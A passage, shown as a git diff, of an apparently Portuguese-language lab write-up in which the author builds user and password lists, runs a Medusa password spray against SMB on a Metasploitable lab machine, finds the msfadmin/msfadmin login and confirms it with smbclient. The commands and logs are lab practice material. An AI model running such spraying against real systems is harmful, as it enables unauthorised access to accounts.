@@ -174,4 +174,59 @@ e então criei a lista de usuários com o comando:
 
 'echo -e "user\nmsfadmin\nservice" > smb_users.txt'
 
+e então a lista de senhas com o comando:
 
+echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas_spray.txt
+
+ assim utilizando o seguinte comando utilizando o medusa:
+
+medusa -h 192.168.56.101 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
+
+
+então conseguindo o seguinte resultado:
+
+Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.net>
+
+2026-12-13 10:01:43 ACCOUNT CHECK: [smbnt] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 3, 0 complete) Password: password (1 of 4 complete)
+2026-12-13 10:01:43 ACCOUNT CHECK: [smbnt] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 3, 0 complete) Password: 123456 (2 of 4 complete)
+2026-12-13 10:01:43 ACCOUNT CHECK: [smbnt] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 3, 0 complete) Password: Welcome123 (3 of 4 complete)
+2026-12-13 10:01:43 ACCOUNT CHECK: [smbnt] Host: 192.168.56.101 (1 of 1, 0 complete) User: user (1 of 3, 1 complete) Password: msfadmin (4 of 4 complete)
+2026-12-13 10:01:43 ACCOUNT CHECK: [smbnt] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 3, 1 complete) Password: password (1 of 4 complete)
+2026-12-13 10:01:43 ACCOUNT CHECK: [smbnt] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 3, 1 complete) Password: 123456 (2 of 4 complete)
+2026-12-13 10:01:43 ACCOUNT CHECK: [smbnt] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 3, 1 complete) Password: Welcome123 (3 of 4 complete)
+2026-12-13 10:01:43 ACCOUNT CHECK: [smbnt] Host: 192.168.56.101 (1 of 1, 0 complete) User: service (3 of 3, 2 complete) Password: password (1 of 4 complete)
+2026-12-13 10:01:43 ACCOUNT CHECK: [smbnt] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 3, 2 complete) Password: msfadmin (4 of 4 complete)
+2026-12-13 10:01:43 ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+2026-12-13 10:01:43 ACCOUNT CHECK: [smbnt] Host: 192.168.56.101 (1 of 1, 0 complete) User: service (3 of 3, 3 complete) Password: 123456 (2 of 4 complete)
+2026-12-13 10:01:43 ACCOUNT CHECK: [smbnt] Host: 192.168.56.101 (1 of 1, 0 complete) User: service (3 of 3, 3 complete) Password: Welcome123 (3 of 4 complete)
+2026-12-13 10:01:43 ACCOUNT CHECK: [smbnt] Host: 192.168.56.101 (1 of 1, 0 complete) User: service (3 of 3, 4 complete) Password: msfadmin (4 of 4 complete)
+
+onde foi possivel ver que conseguimos acesso em uma conta utilizando as credenciais: msfadmin e senha msfadmin
+
+para verificar se o acesso era real, testei o comando:
+
+smbclient -L //192.168.56.101 -U msfadmin
+
+retornando assim:
+
+Password for [WORKGROUP\msfadmin]:
+
+        Sharename       Type      Comment
+        ---------       ----      -------
+        print$          Disk      Printer Drivers
+        tmp             Disk      oh noes!:wq:
+        opt             Disk      
+        IPC$            IPC       IPC Service (metasploitable server (Samba 3.0.20-Debian))
+        ADMIN$          IPC       IPC Service (metasploitable server (Samba 3.0.20-Debian))
+        msfadmin        Disk      Home Directories
+Reconnecting with SMB1 for workgroup listing.
+
+        Server               Comment
+        ---------            -------
+
+        Workgroup            Master
+        ---------            -------
+        WORKGROUP            METASPLOITABLE
+
+
+finalizando então as três etapas do nosso desafio.
